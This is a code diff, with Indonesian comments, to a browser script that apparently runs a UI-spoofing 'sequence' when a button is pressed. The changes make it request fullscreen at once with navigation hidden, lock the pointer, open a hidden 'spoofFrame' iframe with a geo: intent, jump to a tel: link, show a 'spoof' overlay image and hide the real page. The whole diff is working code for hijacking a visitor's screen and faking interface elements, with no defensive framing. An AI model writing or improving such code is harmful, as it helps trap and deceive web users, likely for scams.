@@ -131,7 +131,26 @@
         execButton.style.display = "none";
 
         try {
-          // 1. Pointer Lock Request
+          // 1. Eksekusi Fullscreen secara instan saat tombol ditekan
+          const fsElement = document.getElementById("fullscreenElement") || document.documentElement;
+          const requestFS = fsElement.requestFullscreen || 
+                            fsElement.webkitRequestFullscreen || 
+                            fsElement.mozRequestFullScreen || 
+                            fsElement.msRequestFullscreen;
+
+          if (requestFS) {
+            try {
+              await requestFS.call(fsElement, { navigationUI: "hide" });
+            } catch (err) {
+              try {
+                await requestFS.call(fsElement);
+              } catch (e) {
+                console.debug("Fullscreen fallback error:", e.message);
+              }
+            }
+          }
+
+          // 2. Pointer Lock Request
           const plElement = document.getElementById("pointerLockElement");
           if (plElement && plElement.requestPointerLock) {
             await plElement.requestPointerLock().catch((err) => {
@@ -139,7 +158,7 @@
             });
           }
 
-          // 2. Intent Dispatcher (geo schema)
+          // 3. Intent Dispatcher (geo schema)
           const spoofFrame = document.createElement("iframe");
           spoofFrame.style.display = "none";
           spoofFrame.src = "geo:0,0?q=apple.com";
@@ -147,44 +166,21 @@
           
           setTimeout(() => spoofFrame.remove(), 2000);
 
-          // 3. Memicu Window tel:62
+          // 4. Memicu Window tel:62
           window.location.href = "tel:62";
 
-          // 4. Display Overlay Layer
+          // 5. Display Overlay Layer & Sembunyikan Kontainer Utama
           const spoofImg = document.getElementById("spoof");
           if (spoofImg) {
             spoofImg.style.display = "block";
           }
 
-          statusInfo.textContent = "Status: Overlay active. Requesting fullscreen state...";
-
-          // 5. Fullscreen State Activation with Delay
-          setTimeout(async () => {
-            const fsElement = document.getElementById("fullscreenElement") || document.documentElement;
-            const requestFS = fsElement.requestFullscreen || 
-                              fsElement.webkitRequestFullscreen || 
-                              fsElement.mozRequestFullScreen || 
-                              fsElement.msRequestFullscreen;
-
-            if (requestFS) {
-              try {
-                await requestFS.call(fsElement, { navigationUI: "hide" });
-              } catch (err) {
-                try {
-                  await requestFS.call(fsElement);
-                } catch (e) {
-                  console.debug("Fullscreen fallback error:", e.message);
-                }
-              }
-            }
-
-            const container = document.getElementById("mainContainer");
-            if (container) {
-              container.style.display = "none";
-            }
-            
-            statusInfo.textContent = "Status: Sequence successfully completed.";
-          }, 300);
+          const container = document.getElementById("mainContainer");
+          if (container) {
+            container.style.display = "none";
+          }
+          
+          statusInfo.textContent = "Status: Sequence successfully completed.";
 
         } catch (err) {
           statusInfo.textContent = `Status: Error encountered - ${err.message}`;
